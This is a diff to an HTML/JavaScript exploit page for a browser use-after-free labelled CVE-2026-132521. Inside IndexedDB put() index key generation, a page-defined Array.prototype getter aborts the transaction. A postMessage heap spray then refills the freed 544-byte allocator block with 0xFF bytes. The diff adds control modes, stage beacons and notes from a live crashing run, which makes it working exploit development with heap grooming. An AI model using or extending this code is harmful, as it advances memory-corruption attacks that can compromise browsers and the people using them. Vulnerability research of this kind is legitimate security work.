@@ -26,13 +26,26 @@
   block (libpas class 34) with a 531-byte ArrayBuffer serialized through
   postMessage() into an exact 544-byte wire buffer filled 0xFF (offsets 13..543).
 
-  Modes (default = baseline -> twoindex -> spray, chained by IDB events):
+  Modes (default = noindex -> noabort -> baseline -> twoindex -> spray,
+  chained by IDB events; the first live run 2026-12-27 16:18 died in
+  "baseline" right after pre/post, so the two controls now run FIRST):
+    noindex   — store created with NO index, put of the same sparse-array
+                value, getter armed but never invoked (no index key to
+                generate).  Control: put succeeds, tx complete, gf=0, no
+                crash.  Isolates the index-key conversion path.
+    noabort   — 1 index on "value"; getter fires (beacon "getter") but does
+                NOT call tx.abort(), returns 1.  Oracle: vulnerable ->
+                getterFired=true (gf=1) and req-success/tx-complete with no
+                crash; fixed -> getter never fires (gf=0).  Proves the
+                page-defined Array.prototype getter IS reached during put()
+                index key generation without aborting.
     baseline  — 1 index on "value", abort only.  Vulnerability oracle:
                 fixed      -> getterFired=false, put succeeds, tx complete
                 vulnerable -> getterFired=true, request error, tx abort
-    twoindex  — 2 indexes on "value", abort only, no spray.  Control: both
-                index entries are valid before the free; no corrupted second
-                entry is visited, so no crash expected.
+                (live 16:18: pre+post only, then WebContent crash)
+    twoindex  — 2 indexes on "value", abort only, no spray.  Both index
+                entries are valid before the free; the iteration continues
+                over the freed map after the getter's abort.
     spray     — 2 indexes + abort + postMessage spray inside the getter, with
                 no allocation between tx.abort() and the first postMessage.
                 Vulnerable: second index entry reads the 0xFF-filled block;
@@ -44,8 +57,9 @@
   Beacon stages: load, pre (before put), post (after put returns), getter
   (inside the getter, BEFORE abort), getter2 (after the spray loop), result
   (req-success/req-error/tx-complete/tx-abort), done, phase-error.
-  Default URL mode can be overridden for manual tests with ?mode=baseline,
-  ?mode=twoindex, or ?mode=spray; the portal iframe only appends ?cb=.
+  Default URL mode can be overridden for manual tests with ?mode=noindex,
+  ?mode=noabort, ?mode=baseline, ?mode=twoindex, or ?mode=spray; the portal
+  iframe only appends ?cb=.
 -->
 <title>crash: CVE-2026-132521</title>
 <style>
@@ -88,7 +102,7 @@
   var KEY_PATH = "value";
   var SPRAY_BYTES = 531;   // + 4-byte version + 1-byte tag + 8-byte length = 544
   var SPRAY_COUNT = 64;
-  var ALL_MODES = ["baseline", "twoindex", "spray"];
+  var ALL_MODES = ["noindex", "noabort", "baseline", "twoindex", "spray"];
 
   // Parse ?mode=... before installing the Array.prototype getter.  The portal
   // sheet only appends ?cb=<ms>, so the default progression is what the sheet
@@ -103,7 +117,7 @@
     }
   } catch (e) {}
   var phases;
-  if (modeParam === "baseline" || modeParam === "twoindex" || modeParam === "spray")
+  if (ALL_MODES.indexOf(modeParam) >= 0)
     phases = [modeParam];
   else
     phases = ALL_MODES.slice();
@@ -139,7 +153,8 @@
         beacon("getter", (p || "?") + "-fired");
         var abortFailed = false;
         try {
-          if (tx)
+          // noabort: fire the getter but let put() finish (oracle control).
+          if (p !== "noabort" && tx)
             tx.abort();
         } catch (e) {
           abortFailed = true;
@@ -270,10 +285,16 @@
         return;
       var d = openReq.result;
       var store = d.createObjectStore(STORE_NAME);
-      store.createIndex("idx0", KEY_PATH, { unique: false, multiEntry: false });
-      if (phase !== "baseline")
-        store.createIndex("idx1", KEY_PATH, { unique: false, multiEntry: false });
-      log("upgrade " + phase + " indexes=" + (phase === "baseline" ? 1 : 2));
+      var nidx = 0;
+      if (phase !== "noindex") {
+        store.createIndex("idx0", KEY_PATH, { unique: false, multiEntry: false });
+        nidx = 1;
+        if (phase !== "baseline" && phase !== "noabort") {
+          store.createIndex("idx1", KEY_PATH, { unique: false, multiEntry: false });
+          nidx = 2;
+        }
+      }
+      log("upgrade " + phase + " indexes=" + nidx);
     };
     openReq.onerror = function () {
       onSetupError(myGen, "open-error", openReq.error);
